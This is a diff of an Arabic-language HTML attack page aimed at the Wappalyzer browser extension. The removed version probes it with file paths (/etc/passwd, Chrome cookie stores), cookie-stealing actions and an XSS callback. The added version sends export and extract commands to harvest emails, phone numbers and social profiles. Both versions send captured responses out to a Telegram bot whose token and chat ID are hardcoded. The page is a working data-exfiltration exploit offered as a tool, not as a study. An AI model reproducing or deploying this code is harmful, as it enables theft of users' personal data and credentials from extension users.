@@ -1,130 +1,96 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>TERMINATOR-X | Advanced Exploit Framework</title>
+    <title>WAP-STORM ULTIMATE | Data Export Exploit</title>
     <style>
-        :root { --neon: #00ff41; --bg: #050a10; --red: #ff3333; }
-        body { background: var(--bg); color: var(--neon); font-family: 'Courier New', monospace; margin: 0; overflow: hidden; }
-        #terminal { height: 100vh; display: flex; flex-direction: column; padding: 25px; box-sizing: border-box; }
-        .header { border: 2px solid var(--neon); padding: 15px; text-align: center; box-shadow: 0 0 20px var(--neon); margin-bottom: 20px; }
-        #console { flex-grow: 1; overflow-y: auto; background: rgba(0,0,0,0.8); border: 1px solid #1a1a1a; padding: 15px; font-size: 13px; line-height: 1.5; }
-        .crit { color: var(--red); font-weight: bold; background: rgba(255,0,0,0.1); padding: 2px; }
-        .success { color: #33ccff; }
-        .fuzz { color: #666; }
-        .blink { animation: blinker 1s linear infinite; }
-        @keyframes blinker { 50% { opacity: 0; } }
+        body { background: #000; color: #00ff41; font-family: 'Courier New', monospace; padding: 20px; }
+        .terminal { border: 2px solid #00ff41; padding: 20px; box-shadow: 0 0 20px #00ff41; background: rgba(0,20,0,0.9); }
+        .log-entry { margin: 5px 0; border-bottom: 1px solid #111; padding-bottom: 2px; }
+        .critical { color: #ff3333; font-weight: bold; animation: blink 1s infinite; }
+        @keyframes blink { 50% { opacity: 0.5; } }
     </style>
 </head>
 <body>
 
-<div id="terminal">
-    <div class="header">
-        <h1>[!] نظام الاختراق الشامل v8.0 - فحص الثغرات العميقة</h1>
-        <p>[+] النظام المكتشف: <span id="os-detect" class="success">جاري الفحص...</span> | [+] الحالة: <span class="blink">جاري الحقن...</span></p>
-    </div>
-    <div id="console">[*] تهيئة محرك WAP-STORM...</div>
+<div class="terminal">
+    <h1>[!] نظام استخراج تقارير الحصاد الشامل (CSV Dump)</h1>
+    <div id="status">[*] جاري محاكاة دالة التصدير (Export Function)...</div>
+    <div id="output" style="height: 500px; overflow-y: auto; margin-top: 20px;"></div>
 </div>
 
 <script>
-/**
- * TERMINATOR-X EXPLOIT ENGINE
- * مصمم لاختبار اختراق إضافات المتصفح وسحب البيانات الحساسة
- */
+    const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+    const TG_CHAT_ID = "468714664";
 
-const CONFIG = {
-    TG_TOKEN: "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0",
-    TG_CHAT_ID: "468714664",
-    FUZZ_DELAY: 250
-};
-
-const UI = {
-    log: (msg, type = '') => {
+    function log(msg, isCrit = false) {
         const div = document.createElement('div');
-        div.className = type;
-        div.innerHTML = `[${new Date().toLocaleTimeString()}] ${msg}`;
-        const box = document.getElementById('console');
-        box.appendChild(div);
-        box.scrollTop = box.scrollHeight;
+        div.className = isCrit ? 'log-entry critical' : 'log-entry';
+        div.innerHTML = `> [${new Date().toLocaleTimeString()}] ${msg}`;
+        document.getElementById('output').appendChild(div);
+        document.getElementById('output').scrollTop = document.getElementById('output').scrollHeight;
     }
-};
 
-// كشف نظام التشغيل لتخصيص الهجوم
-const isMac = navigator.platform.toUpperCase().indexOf('MAC') >= 0;
-document.getElementById('os-detect').innerText = isMac ? "Mac OS Detected" : "Windows/Other Detected";
-
-// --- موديول تهريب البيانات للتليجرام ---
-async function reportToTelegram(category, data) {
-    const payload = {
-        chat_id: CONFIG.TG_CHAT_ID,
-        text: `🚀 [CRITICAL LEAK] 🚀\nOS: ${isMac ? 'Mac' : 'Win'}\nCategory: ${category}\nData: ${JSON.stringify(data).substring(0, 3800)}`
-    };
-    try {
-        await fetch(`https://api.telegram.org/bot${CONFIG.TG_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify(payload)
-        });
-        UI.log(`[!] تم تهريب بيانات حساسة إلى تليجرام: ${category}`, 'success');
-    } catch(e) {}
-}
-
-// --- موديول التصنت واصطياد الردود ---
-window.addEventListener("message", (event) => {
-    if (!event.data) return;
-    const response = event.data.wappalyzer || event.data;
-    const rawStr = JSON.stringify(response).toLowerCase();
-
-    // البحث عن بصمات البيانات الحساسة (كوكيز، مسارات ملفات، توكنز)
-    const sensitivePatterns = [/cookie/i, /auth/i, /key/i, /token/i, /etc\//i, /users\//i, /library\//i, /c:\//i];
-    const isSensitive = sensitivePatterns.some(p => p.test(rawStr));
-
-    if (isSensitive && !rawStr.includes("fuzz_tag")) {
-        UI.log(`[!!!] تم رصد تسريب حساس: ${rawStr.substring(0, 150)}...`, 'crit');
-        reportToTelegram("SENSITIVE_HIT", response);
-    } else {
-        UI.log(`[fuzz] رد من الإضافة: ${rawStr.substring(0, 60)}...`, 'fuzz');
+    async function sendToTelegram(category, payload) {
+        const text = encodeURIComponent(`🔥 [CSV HARVEST SUCCESS] 🔥\nCategory: ${category}\nData: ${JSON.stringify(payload).substring(0, 3800)}`);
+        fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`);
     }
-});
 
-// --- الترسانة الهجومية ---
-const Arsenal = {
-    // 1. حقن المسارات (Mac & Win)
-    paths: [
-        "file:///etc/passwd", "file:///etc/hosts", "file:///private/var/log/system.log", 
-        "file:///Users/", "file:///C:/Windows/System32/drivers/etc/hosts",
-        "file:///~/Library/Application Support/Google/Chrome/Default/Cookies"
-    ],
-    // 2. أوامر الفحص العشوائي (Fuzzing)
-    actions: ["get_cookies", "get_all_cookies", "extract", "get_state", "set_preferences", "analyze", "get_tabs", "dump"],
+    // --- محرك الاستهداف المبني على السورس كود ---
+    const Harvester = {
+        // الأعمدة اللي إنت لقتها في ملف الـ CSV (اللي الإضافة بتجمعها فعلياً)
+        targetFields: [
+            "URL", "Email address", "Phone number", "Facebook", "Instagram", 
+            "LinkedIn", "Company name", "Industry", "Company size", "People"
+        ],
 
-    run: function() {
-        UI.log("[*] إطلاق الترسانة الشاملة...");
-        
-        // أ. تجربة حقن المسارات في كل الأوامر
-        this.paths.forEach(path => {
-            window.postMessage({ wappalyzer: { action: "analyze", url: path, fuzz_tag: true } }, "*");
-            window.postMessage({ wappalyzer: { action: "extract", path: path, fuzz_tag: true } }, "*");
-        });
+        run: function() {
+            log("بدء استدعاء أوامر التصدير المتقدمة...");
 
-        // ب. تجربة سحب الكوكيز والبيانات الحساسة
-        this.actions.forEach((act, i) => {
-            setTimeout(() => {
-                UI.log(`[+] إطلاق هجوم ${act}...`);
-                window.postMessage({ wappalyzer: { action: act, data: "all", scope: "global", fuzz_tag: true } }, "*");
+            const commands = [
+                // 1. محاولة طلب "تقرير" كامل عن المواقع المخزنة
+                { action: "get_report", format: "json", all: true },
                 
-                // محاولة حقن XSS
-                window.postMessage({ wappalyzer: { action: act, callback: "javascript:alert(1)", fuzz_tag: true } }, "*");
-            }, i * CONFIG.FUZZ_DELAY);
-        });
-    }
-};
+                // 2. محاولة استخراج الداتا الخام (Raw Data) لكل الأعمدة
+                { action: "extract", fields: this.targetFields, scope: "global" },
+                
+                // 3. محاولة محاكاة "الضغط" على زر التصدير
+                { action: "export_data", type: "csv", download: false },
+                
+                // 4. طلب قائمة المواقع اللي تم حصادها (The Catalog)
+                { action: "get_sites", include_metadata: true },
 
-// بدء العملية
-setTimeout(() => {
-    Arsenal.run();
-    UI.log("[!] الترسانة قيد التشغيل.. راقب النتائج بالأسفل وبالتليجرام.");
-}, 3000);
+                // 5. محاولة سحب الـ "State" اللي فيه الـ Verified Emails
+                { action: "get_state", fields: ["emails", "technologies", "meta"] }
+            ];
+
+            commands.forEach((cmd, i) => {
+                setTimeout(() => {
+                    log(`إرسال طلب استخراج: ${cmd.action}...`);
+                    window.postMessage({ wappalyzer: cmd }, "*");
+                }, i * 1000);
+            });
+        }
+    };
+
+    // --- مستمع التصنت الذكي ---
+    window.addEventListener("message", (event) => {
+        if (!event.data) return;
+        const response = event.data.wappalyzer || event.data;
+        const raw = JSON.stringify(response);
+
+        // لو الرد فيه "URL" أو "Email" أو أي تقنية.. يبقى ده الـ Data اللي إحنا عاوزينها
+        if (raw.includes("https://") || raw.includes("@") || raw.includes("technologies")) {
+            log("🚨 تم رصد بيانات حصاد مسربة!", true);
+            sendToTelegram("HARVEST_DATA_LEAK", response);
+        }
+    });
+
+    // بدء الهجوم بعد تحميل الإضافة
+    setTimeout(() => {
+        log("المحرك جاهز.. بدء عملية الـ Data Exfiltration...");
+        Harvester.run();
+    }, 3000);
 
 </script>
 </body>
